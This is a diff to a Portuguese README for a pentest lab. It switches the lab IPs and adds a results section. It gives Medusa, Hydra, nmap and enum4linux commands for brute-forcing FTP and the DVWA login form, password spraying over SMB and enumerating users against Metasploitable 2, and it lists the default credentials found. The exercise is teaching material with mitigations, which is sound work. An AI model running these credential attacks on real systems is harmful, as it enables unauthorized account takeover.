@@ -105,13 +105,13 @@ medusa -M web-form -q     # mostra as opções do módulo web-form
 │   │   Kali Linux      │        │   Metasploitable 2    │    │
 │   │   (ATACANTE)      │        │   (ALVO + DVWA)       │    │
 │   │                   │        │                       │    │
-│   │ 192.168.56.102    │◄──────►│ 192.168.56.101        │    │
+│   │ 192.168.122.130    │◄──────►│ 192.168.122.128        │    │
 │   │                   │ rede   │                       │    │
 │   │ Medusa, Nmap,     │ host-  │ FTP (21), SMB (139/   │    │
 │   │ enum4linux        │ only   │ 445), HTTP (80/DVWA)  │    │
 │   └──────────────────┘        └──────────────────────┘    │
 │                                                            │
-│              Rede host-only: 192.168.56.0/24               │
+│              Rede host-only: 192.168.122.0/24               │
 │              (SEM acesso à internet / rede real)           │
 └──────────────────────────────────────────────────────────┘
 ```
@@ -129,7 +129,7 @@ medusa -M web-form -q     # mostra as opções do módulo web-form
 
 ### 1. Rede host-only no VirtualBox
 
-No VirtualBox: **Arquivo → Ferramentas → Gerenciador de Rede → Redes Somente-Hospedeiro → Criar**. Isso cria o adaptador `vboxnet0` (geralmente `192.168.56.1/24`).
+No VirtualBox: **Arquivo → Ferramentas → Gerenciador de Rede → Redes Somente-Hospedeiro → Criar**. Isso cria o adaptador `vboxnet0` (geralmente `192.168.122.0/24`).
 
 Em **cada VM**: *Configurações → Rede → Adaptador 1 → Conectado a: **Rede somente hospedeiro (host-only)***.
 
@@ -138,19 +138,19 @@ Em **cada VM**: *Configurações → Rede → Adaptador 1 → Conectado a: **Red
 No **Metasploitable 2** (login padrão: `msfadmin` / `msfadmin`):
 
 ```bash
-ifconfig       # anote o IP, ex.: 192.168.56.101
+ifconfig       # anote o IP, ex.: 192.168.122.128
 ```
 
 No **Kali**:
 
 ```bash
-ip a           # anote o IP, ex.: 192.168.56.102
+ip a           # anote o IP, ex.: 192.168.122.130
 ```
 
 ### 3. Testar conectividade
 
 ```bash
-ping -c 4 192.168.56.101
+ping -c 4 192.168.122.128
 ```
 
 ### 4. Criar a pasta de trabalho e registrar tudo
@@ -168,13 +168,13 @@ script -a laboratorio.log      # grava toda a sessão do terminal em um log
 Antes de atacar, **mapeamos** os serviços expostos no alvo:
 
 ```bash
-nmap -sV -p- 192.168.56.101 -oN images/nmap_full.txt
+nmap -sV -p- 192.168.122.128 -oN images/nmap_full.txt
 ```
 
 Varredura focada nos serviços deste desafio:
 
 ```bash
-nmap -sV -p 21,80,139,445 192.168.56.101
+nmap -sV -p 21,80,139,445 192.168.122.128
 ```
 
 Saída esperada (resumida):
@@ -198,7 +198,7 @@ O serviço **FTP (porta 21)** do Metasploitable usa o `vsftpd 2.3.4`. Vamos tent
 ### Comando
 
 ```bash
-medusa -h 192.168.56.101 \
+medusa -h 192.168.122.128 \
        -U wordlists/usuarios.txt \
        -P wordlists/senhas.txt \
        -M ftp \
@@ -217,7 +217,7 @@ medusa -h 192.168.56.101 \
 ### Resultado esperado
 
 ```
-ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+ACCOUNT FOUND: [ftp] Host: 192.168.122.128 User: msfadmin Password: msfadmin [SUCCESS]
 ```
 
 > 📸 *Salve o print em `images/02-ftp-medusa.png`.*
@@ -225,7 +225,7 @@ ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUC
 ### Dica: senha vazia e usuário = senha
 
 ```bash
-medusa -h 192.168.56.101 -U wordlists/usuarios.txt -e ns -M ftp
+medusa -h 192.168.122.128 -U wordlists/usuarios.txt -e ns -M ftp
 ```
 
 O `-e ns` testa automaticamente **senha em branco** (`n`) e **senha igual ao nome de usuário** (`s`) — falhas extremamente comuns.
@@ -234,11 +234,11 @@ O `-e ns` testa automaticamente **senha em branco** (`n`) e **senha igual ao nom
 
 ## 🌐 Cenário 2 — Força bruta no formulário web (DVWA)
 
-O **DVWA** (*Damn Vulnerable Web Application*) roda no Metasploitable em `http://192.168.56.101/dvwa`. Ele tem uma página dedicada de **Brute Force** que automatizaremos.
+O **DVWA** (*Damn Vulnerable Web Application*) roda no Metasploitable em `http://192.168.122.128/dvwa`. Ele tem uma página dedicada de **Brute Force** que automatizaremos.
 
 ### Preparação
 
-1. Acesse `http://192.168.56.101/dvwa` no navegador do Kali.
+1. Acesse `http://192.168.122.128/dvwa` no navegador do Kali.
 2. Login padrão do DVWA: **`admin` / `password`**.
 3. Vá em **DVWA Security** e ajuste o nível para **`low`**.
 4. Capture o **cookie de sessão**: pressione `F12 → Application/Storage → Cookies`. Anote o `PHPSESSID` e o `security=low`.
@@ -248,7 +248,7 @@ O **DVWA** (*Damn Vulnerable Web Application*) roda no Metasploitable em `http:/
 A página de brute force do DVWA usa o método **GET**. É preciso enviar o cookie da sessão autenticada:
 
 ```bash
-medusa -h 192.168.56.101 \
+medusa -h 192.168.122.128 \
        -u admin \
        -P wordlists/senhas.txt \
        -M web-form \
@@ -268,7 +268,7 @@ medusa -h 192.168.56.101 \
 ### Resultado esperado
 
 ```
-ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: password [SUCCESS]
+ACCOUNT FOUND: [web-form] Host: 192.168.122.128 User: admin Password: password [SUCCESS]
 ```
 
 > 📸 *Salve o print em `images/03-dvwa-medusa.png`.*
@@ -278,7 +278,7 @@ ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: password [S
 Caso prefira comparar ferramentas, o mesmo ataque com **Hydra**:
 
 ```bash
-hydra -l admin -P wordlists/senhas.txt 192.168.56.101 \
+hydra -l admin -P wordlists/senhas.txt 192.168.122.128 \
   http-get-form "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:H=Cookie: security=low; PHPSESSID=COLE_AQUI:Username and/or password incorrect"
 ```
 
@@ -293,13 +293,13 @@ No **password spraying**, invertemos a lógica: testamos **uma senha comum contr
 Antes de pulverizar, precisamos saber **quais usuários existem**. Usamos o `enum4linux`:
 
 ```bash
-enum4linux -U 192.168.56.101 | tee images/smb_usuarios.txt
+enum4linux -U 192.168.122.128 | tee images/smb_usuarios.txt
 ```
 
 Ou com Nmap:
 
 ```bash
-nmap --script smb-enum-users.nse -p 445 192.168.56.101
+nmap --script smb-enum-users.nse -p 445 192.168.122.128
 ```
 
 Usuários típicos descobertos no Metasploitable: `msfadmin`, `user`, `service`, `postgres`, `klog`, `sys`, `root`, `games`, `nobody`...
@@ -309,7 +309,7 @@ Usuários típicos descobertos no Metasploitable: `msfadmin`, `user`, `service`,
 ### 3.2 O spraying com Medusa (módulo `smbnt`)
 
 ```bash
-medusa -h 192.168.56.101 \
+medusa -h 192.168.122.128 \
        -U wordlists/usuarios.txt \
        -p "msfadmin" \
        -M smbnt \
@@ -320,13 +320,13 @@ medusa -h 192.168.56.101 \
 Repetindo com outra senha comum do laboratório:
 
 ```bash
-medusa -h 192.168.56.101 -U wordlists/usuarios.txt -p "user" -M smbnt
+medusa -h 192.168.122.128 -U wordlists/usuarios.txt -p "user" -M smbnt
 ```
 
 ### Resultado esperado
 
 ```
-ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+ACCOUNT FOUND: [smbnt] Host: 192.168.122.128 User: msfadmin Password: msfadmin [SUCCESS]
 ```
 
 > 📸 *Salve o print em `images/05-smb-spraying.png`.*
@@ -362,13 +362,13 @@ Encontrar a senha é só metade do trabalho — é preciso **provar que o acesso
 
 **FTP:**
 ```bash
-ftp 192.168.56.101
+ftp 192.168.122.128
 # Name: msfadmin / Password: msfadmin → login efetuado
 ```
 
 **SMB:**
 ```bash
-smbclient -L //192.168.56.101/ -U msfadmin
+smbclient -L //192.168.122.128/ -U msfadmin
 ```
 
 **DVWA:** fazer login no navegador com `admin:password` e confirmar a sessão.
@@ -401,6 +401,59 @@ sudo apt install fail2ban
 sudo systemctl enable --now fail2ban
 # jail.local → maxretry = 3, bantime = 3600
 ```
+
+---
+
+## 📸 Evidências da Execução
+
+Laboratório executado em **20/12/2026**, alvo **Metasploitable 2** em `192.168.122.128`.
+
+### 0. Conectividade (rede host-only)
+As VMs se enxergam — 0% de perda de pacotes.
+
+![Ping](images/00-ping.png)
+
+### 1. Reconhecimento com Nmap
+Portas e serviços do alvo confirmados: FTP (vsftpd 2.3.4), HTTP (Apache 2.2.8) e Samba.
+
+![Nmap](images/01-nmap.png)
+
+### 2. Cenário FTP — Força bruta
+Credencial `msfadmin:msfadmin` encontrada pelo Medusa:
+
+![FTP Medusa](images/02-ftp-medusa.png)
+
+**Validação do acesso** — login real no FTP e listagem do diretório remoto:
+
+![FTP Validação](images/03-ftp-validacao.png)
+
+### 3. Cenário SMB — Enumeração + Password spraying
+Enumeração de usuários via `enum4linux`:
+
+![enum4linux](images/04-enum4linux.png)
+
+Password spraying com Medusa — `msfadmin:msfadmin` com acesso **ADMIN$**:
+
+![SMB Spraying](images/05-smb-spraying.png)
+
+### 4. Cenário Web (DVWA) — Força bruta em formulário
+Cookie de sessão (`PHPSESSID` + `security=low`) obtido após login no DVWA:
+
+![DVWA Cookie](images/06-dvwa-cookie.png)
+
+Ataque ao formulário com o módulo `web-form` do Medusa — `admin:password` encontrada:
+
+![DVWA Medusa](images/07-dvwa-medusa.png)
+
+### 📊 Resumo dos resultados
+
+| Cenário | Serviço | Porta | Credencial descoberta | Observação |
+|---|---|---|---|---|
+| FTP | vsftpd 2.3.4 | 21 | `msfadmin` / `msfadmin` | Login validado |
+| SMB | Samba | 445 | `msfadmin` / `msfadmin` | Acesso ADMIN$ |
+| Web | DVWA (nível low) | 80 | `admin` / `password` | Via módulo web-form |
+
+> Todas as credenciais eram **padrão/fracas** e foram quebradas em **segundos** — a evidência prática do porquê senhas fortes, rate limiting e MFA são indispensáveis.
 
 ---
 
